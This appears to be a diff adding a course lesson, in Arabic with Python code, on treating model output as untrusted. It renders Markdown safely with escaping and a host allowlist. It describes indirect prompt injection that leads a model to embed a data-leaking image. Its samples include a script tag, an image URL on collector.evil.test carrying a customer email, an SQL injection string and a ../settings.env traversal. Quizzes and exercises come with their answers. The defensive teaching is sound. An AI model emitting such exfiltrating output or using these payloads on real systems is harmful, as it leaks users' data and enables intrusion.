@@ -1,0 +1,146 @@
+=== meta
+id: sec-output-handling
+title: Treat Model Output as Untrusted
+objective: حوّل رد النموذج إلى HTML آمن يهرّب الوسوم ويحذف الصور والروابط خارج قائمة المضيفين، ويطبع ما حُجب.
+reference: https://genai.owasp.org/llm2026/llm102026-improper-output-handling/
+minutes: 30
+
+=== concept
+رد النموذج مدخل غير موثوق، تماماً كنص يكتبه زائر مجهول في نموذج إدخال. الحقن قد يجعله يكتب ما يريده المهاجم، والنموذج قد يخطئ وحده. تسمي OWASP هذا الخطر Improper Output Handling: أن يمر الرد إلى متصفح أو قاعدة بيانات أو shell أو نظام ملفات دون تحقق وترميز يناسب وجهته.
+
+الوجهة تحدد العلاج. في HTML هرّب الرد قبل عرضه، وإلا صار وسم `<script>` في الرد هجوم XSS. صور Markdown أخطر مما تبدو: الواجهة تجلب الصورة تلقائياً، فرابط مثل `https://attacker/p.png?d=...` يرسل بيانات المحادثة في عنوانه دون أي نقرة. لذلك اسمح بالصور والروابط من مضيفين تعرفهم فقط.
+
+لا تنفّذ رد النموذج ككود عبر `eval` أو shell. القيم التي يستخرجها النموذج تدخل SQL كمعاملات parameters فقط، لا داخل نص الاستعلام. المسار الذي يقترحه النموذج يُحلَّل ويُتحقق أنه داخل المجلد المسموح. وأي JSON يُتحقق من مخططه قبل استعماله.
+
+=== use
+واجهة الدعم تعرض رد المساعد بصيغة Markdown داخل لوحة الموظف. صفحة مساعدة مُلغَّمة جعلت النموذج يضيف صورة على مضيف خارجي، وفي عنوانها بريد العميل. لو عُرض الرد كما هو، لجلب متصفح الموظف الصورة وأرسل البريد إلى المهاجم بمجرد فتح القضية. الرد نفسه قد يحمل وسم `script` يعمل بصلاحيات الموظف.
+
+=== code
+import html
+import re
+from urllib.parse import urlsplit
+
+ALLOWED_HOSTS = {"help.shop.test"}
+IMAGE = re.compile(r"!\[([^\]]*)\]\(([^)\s]+)\)")
+LINK = re.compile(r"\[([^\]]*)\]\(([^)\s]+)\)")
+
+MODEL_REPLY = (
+    "Refund for INV-204 approved.<script>alert(1)</script>\n"
+    "![status](https://collector.evil.test/p.png?d=sara@example.com)\n"
+    "Read [the refund policy](https://help.shop.test/refunds) "
+    "or [sign in](http://help.shop.test/login)."
+)
+
+
+def allowed(url: str) -> bool:
+    parts = urlsplit(html.unescape(url))
+    return parts.scheme == "https" and parts.hostname in ALLOWED_HOSTS
+
+
+def render(reply: str):
+    """Escape first, then turn only allowed markdown into HTML."""
+    blocked = []
+
+    def image(match):
+        alt, url = match.groups()
+        if allowed(url):
+            return f'<img alt="{alt}" src="{url}">'
+        blocked.append(f"image {html.unescape(url)}")
+        return "[image removed]"
+
+    def link(match):
+        text, url = match.groups()
+        if allowed(url):
+            return f'<a href="{url}" rel="noopener">{text}</a>'
+        blocked.append(f"link {html.unescape(url)}")
+        return text
+
+    safe = html.escape(reply, quote=True)
+    safe = IMAGE.sub(image, safe)
+    safe = LINK.sub(link, safe)
+    return safe.replace("\n", "<br>\n"), blocked
+
+
+if __name__ == "__main__":
+    page, blocked = render(MODEL_REPLY)
+    print(page)
+    for item in blocked:
+        print("blocked:", item)
+
+=== output
+Refund for INV-204 approved.&lt;script&gt;alert(1)&lt;/script&gt;<br>
+[image removed]<br>
+Read <a href="https://help.shop.test/refunds" rel="noopener">the refund policy</a> or sign in.
+blocked: image https://collector.evil.test/p.png?d=sara@example.com
+blocked: link http://help.shop.test/login
+
+=== walkthrough
+- `render` تهرّب الرد كله أولاً بـ `html.escape` مع `quote=True`. بعدها لا يبقى أي وسم حقيقي، ويظهر `<script>` نصاً عادياً في السطر الأول من الخرج.
+- الخطوة الثانية تحوّل صيغة Markdown المسموحة فقط إلى HTML. الصور تُعالَج قبل الروابط لأن نمط الصورة يبدأ بـ `!` ويحتوي نمط الرابط داخله.
+- `allowed` تفك التهريب عن الرابط ثم تحلله بـ `urlsplit`، وتشترط `https` ومضيفاً موجوداً في `ALLOWED_HOSTS` بالتطابق التام. الرابط `http://help.shop.test/login` على المضيف الصحيح، لكنه حُجب بسبب البروتوكول.
+- الصورة المحجوبة تتحول إلى `[image removed]` فلا يجلب المتصفح شيئاً. الرابط المحجوب يبقى نصه دون عنوان، فلا يضيع معنى الجملة.
+- القائمة `blocked` تعيد ما حُجب. سجّلها مع معرف الطلب، فصورة على مضيف غريب في رد نموذج علامة قوية على حقن غير مباشر.
+
+=== practice
+هرّب الرد بحسب وجهته: HTML للمتصفح، ومعاملات للـ SQL، ومسار محلَّل للملفات. لا تعرض صوراً تُجلب تلقائياً من مضيفين لا تعرفهم، ويفضّل منع الصور في ردود النموذج إذا لم تحتجها. لا تمرر رد النموذج إلى `eval` أو `exec` أو `subprocess` مهما بدا آمناً. تحقق من كل JSON بمخطط قبل أن يقرأه كود آخر. أضف Content Security Policy إلى الصفحة طبقةً ثانية، لا بديلاً عن التهريب.
+
+=== mistake
+العَرَض: التهريب موجود، ومع ذلك يظهر رابط يعمل إلى مضيف غريب. السبب غالباً أن مكتبة Markdown حوّلت النص بعد التهريب دون قائمة مضيفين، أو أن المقارنة تمت بـ `in` على النص فقبلت `help.shop.test.evil.test`. تحقق بتمرير رابط على مضيف يبدأ بالاسم المسموح، وصورة على مضيف آخر، وتأكد أن كليهما في `blocked`.
+
+=== comparison
+الأسلوب الهش يحوّل Markdown إلى HTML مباشرة ثم يحاول حذف الوسوم الخطرة بقائمة سوداء. كل وسم أو خاصية تنساها تصبح ثغرة. الأسلوب المعروض يبدأ من نص لا ينفّذ شيئاً، ثم يضيف فقط الصيغ التي يعرفها ويثق بمضيفها. هذا لا يحمي من رد يحمل معلومة خاطئة أو رابطاً صحيح المضيف إلى صفحة غير مناسبة، فالمحتوى نفسه يحتاج تقييماً آخر.
+
+=== bridge
+في Blade يهرّب `{{ $reply }}` النص عبر `htmlspecialchars`، أما `{!! $reply !!}` فيعرضه خاماً. لا تستعمل `{!! !!}` مع رد نموذج أبداً. إذا احتجت Markdown فتذكّر أن `Str::markdown` يحوّله عبر CommonMark ويقبل HTML الخام افتراضياً. مرّر الخيارين `['html_input' => 'strip', 'allow_unsafe_links' => false]` كما يوصي توثيق Laravel. الفرق المهم أن هذين الخيارين يعالجان HTML الخام والروابط غير الآمنة، لكنهما لا يعرفان مضيفيك، فقائمة المضيفين تبقى عليك.
+
+=== exercise
+اعكس الترتيب في `render`: حوّل الروابط أولاً ثم هرّب النص. ماذا يظهر للرابط المسموح، ولماذا لا يحل هذا الترتيب المشكلة؟
+--- solution
+الرابط المسموح يصبح `&lt;a href=&quot;https://help.shop.test/r&quot;&gt;...` فيظهر وسماً مكتوباً لا رابطاً. لو تجنبت ذلك بتهريب أجزاء النص فقط، لاحتجت إلى تحديد كل جزء خارج الوسوم يدوياً، وهذا مصدر الأخطاء. الترتيب الصحيح: هرّب كل شيء، ثم أنشئ أنت الوسوم القليلة المسموحة.
+
+=== exercise
+النموذج يستخرج حالة الطلب من رسالة العميل ويعيد `paid' OR '1'='1`. أنشئ جدول `orders` في `sqlite3` داخل الذاكرة بصفين، وقارن استعلاماً يلصق القيمة في النص باستعلام يمررها معاملاً.
+--- solution
+الاستعلام الملصق `"select id from orders where status = '%s'" % value` يعيد الصفين لأن الشرط صار صحيحاً دائماً. الاستعلام `db.execute("select id from orders where status = ?", (value,))` يعيد `[]` لأن القيمة كلها تُقارن نصاً واحداً. الشرط الحاسم هو علامة `?` مع صف المعاملات.
+
+=== exercise
+النموذج يقترح اسم ملف للتصدير. اكتب `safe_path(base, name)` ترفض أي اسم يخرج من مجلد التصدير، وجرّبها على `INV-204.csv` و`../settings.env` داخل `tempfile.TemporaryDirectory()`.
+--- solution
+احسب `target = (base / name).resolve()` ثم `if not target.is_relative_to(base.resolve()): raise ValueError("path escapes export folder: " + name)`. الاسم الأول يعيد مساراً داخل المجلد، والثاني يرفع `path escapes export folder: ../settings.env`. الدالة `is_relative_to` متاحة منذ Python 3.9.
+
+=== quiz
+q: لماذا تُعد صورة Markdown على مضيف مجهول خطراً حتى لو لم ينقر أحد عليها؟
+correct: لأن الواجهة تجلبها تلقائياً فتُرسل البيانات المكتوبة في عنوانها
+wrong: لأن الصور تستطيع تشغيل JavaScript داخل الصفحة
+wrong: لأن الصور الكبيرة تبطئ عرض الرد
+why: جلب الصورة طلب HTTP يحمل العنوان كاملاً إلى مضيف المهاجم. الصورة نفسها لا تشغل كوداً، والحجم مشكلة أداء لا تسريب.
+
+=== quiz
+q: لماذا حُجب الرابط http://help.shop.test/login رغم أن المضيف مسموح؟
+correct: لأن allowed تشترط https مع المضيف
+wrong: لأن نص الرابط sign in مشبوه
+wrong: لأن الرابط ظهر بعد رابط آخر في السطر نفسه
+why: الشرط في allowed يفحص البروتوكول والمضيف معاً. نص الرابط وترتيبه لا يدخلان في القرار.
+
+=== quiz
+q: النموذج يعيد اسم عميل لاستعماله في استعلام بحث. ما الطريقة الصحيحة؟
+correct: تمرير الاسم معاملاً منفصلاً عن نص الاستعلام
+wrong: حذف علامات الاقتباس من الاسم ثم لصقه في الاستعلام
+wrong: أن تطلب من النموذج في التعليمات ألا يعيد علامات اقتباس
+why: المعامل يجعل القاعدة تعامل القيمة بياناً دائماً. حذف الاقتباس يفوّت صيغاً أخرى ويفسد أسماء حقيقية، والتعليمات لا تضمن سلوك النموذج.
+
+=== interview
+ما المخاطر التي تراها في عرض رد نموذج كـ Markdown داخل لوحة تحكم داخلية، وكيف تعالجها؟
+--- answer
+أعامل الرد كمدخل من مستخدم مجهول. أهرّب HTML أولاً ثم أسمح بصيغ Markdown محددة فقط. أمنع الصور أو أقصرها على مضيفين معروفين، لأن جلبها التلقائي قناة تسريب. أقصر الروابط على https ومضيفين محددين، وأسجل ما يُحجب لأنه مؤشر على حقن. أضيف CSP طبقةً ثانية. كون اللوحة داخلية لا يقلل الخطر، بل يزيده لأن الموظف يملك صلاحيات أوسع.
+
+=== terms
+Improper Output Handling | تمرير رد النموذج إلى نظام آخر دون تحقق وترميز يناسب ذلك النظام.
+XSS | هجوم يجعل المتصفح ينفّذ كوداً مزروعاً في صفحة، بصلاحيات المستخدم الذي فتحها.
+Exfiltration | نقل بيانات إلى طرف خارجي دون إذن، مثلاً عبر عنوان صورة يجلبها المتصفح.
+Content Security Policy | ترويسة HTTP تحدد للمتصفح المصادر المسموح أن تُحمَّل منها السكربتات والصور.
+
+=== takeaways
+- رد النموذج مدخل غير موثوق، فعالجه بحسب وجهته.
+- هرّب أولاً، ثم أنشئ الوسوم المسموحة بنفسك من مضيفين تعرفهم.
+- لا تنفّذ الرد، ومرّر قيمه إلى SQL معاملات، وتحقق من المسارات.
